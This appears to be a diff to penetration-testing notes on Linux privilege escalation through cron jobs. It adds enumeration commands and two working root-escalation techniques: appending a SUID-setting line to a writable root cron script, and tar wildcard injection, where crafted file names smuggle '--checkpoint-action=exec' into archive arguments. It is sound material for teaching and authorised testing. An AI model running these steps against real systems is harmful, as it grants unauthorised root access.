@@ -17,9 +17,53 @@ Cron jobs create privilege escalation paths when recurring root tasks execute wr
 ## Quick Checks
 
 ```bash
+crontab -l
 cat /etc/crontab
 ls -la /etc/cron.*
+cat /etc/cron* 2>/dev/null
+find /etc/cron* -type f -exec ls -la {} \; 2>/dev/null
+find /var/spool/cron -type f -exec ls -la {} \; 2>/dev/null
 systemctl list-timers --all
+```
+
+## Writable Cron Targets
+
+Look for scripts or directories that a privileged cron job executes and a low-privileged user can modify.
+
+```bash
+find /etc/cron* -type f -writable 2>/dev/null
+find / -writable -type f -path "*cron*" 2>/dev/null
+```
+
+Use `pspy64` when cron jobs are short-lived or not visible in static files:
+
+```bash
+./pspy64
+```
+
+If a root cron job runs a writable script, a simple validation path is to set a SUID bit on Bash and wait for the schedule to execute:
+
+```bash
+echo 'chmod +s /bin/bash' >> /path/to/writable/script.sh
+/bin/bash -p
+```
+
+### Wildcard Injection
+
+If a cron job uses archive commands with wildcards over a writable directory, filenames can become command options.
+
+```bash
+cd /var/www/
+echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > exploit.sh
+chmod +x exploit.sh
+touch -- "--checkpoint=1"
+touch -- "--checkpoint-action=exec=sh exploit.sh"
+```
+
+After the cron job runs:
+
+```bash
+/tmp/bash -p
 ```
 
 <table data-view="cards" data-full-width="false" data-search="false"><thead><tr><th></th><th></th><th></th><th data-hidden data-card-target data-type="content-ref"></th></tr></thead><tbody><tr><td><h3><i class="fa-clock" style="color:$primary;">:clock:</i></h3></td><td><h4>pspy64 Cron Enumeration</h4></td><td>pspy64 Tool notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.</td><td><a href="pspy64-cron-enumeration-linux-privilege-escalation.md">pspy64-cron-enumeration-linux-privilege-escalation.md</a></td></tr><tr><td><h3><i class="fa-clock" style="color:$primary;">:clock:</i></h3></td><td><h4>Modified Bash Script Cron Job</h4></td><td>Cron Jobs - Modified Script (Bash) notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.</td><td><a href="modified-bash-script-cron-job-linux-privilege-escalation.md">modified-bash-script-cron-job-linux-privilege-escalation.md</a></td></tr><tr><td><h3><i class="fa-clock" style="color:$primary;">:clock:</i></h3></td><td><h4>Modified Python Script Cron Job</h4></td><td>Cron Jobs - Modified Script (Python) notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.</td><td><a href="modified-python-script-cron-job-linux-privilege-escalation.md">modified-python-script-cron-job-linux-privilege-escalation.md</a></td></tr><tr><td><h3><i class="fa-clock" style="color:$primary;">:clock:</i></h3></td><td><h4>ImageMagick Cron Abuse</h4></td><td>Cron Jobs - ImageMagick Exploitation notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.</td><td><a href="imagemagick-cron-abuse-linux-privilege-escalation.md">imagemagick-cron-abuse-linux-privilege-escalation.md</a></td></tr><tr><td><h3><i class="fa-clock" style="color:$primary;">:clock:</i></h3></td><td><h4>Logstash Cron Abuse</h4></td><td>Cron Jobs (Logstash) notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.</td><td><a href="logstash-cron-abuse-linux-privilege-escalation.md">logstash-cron-abuse-linux-privilege-escalation.md</a></td></tr></tbody></table>
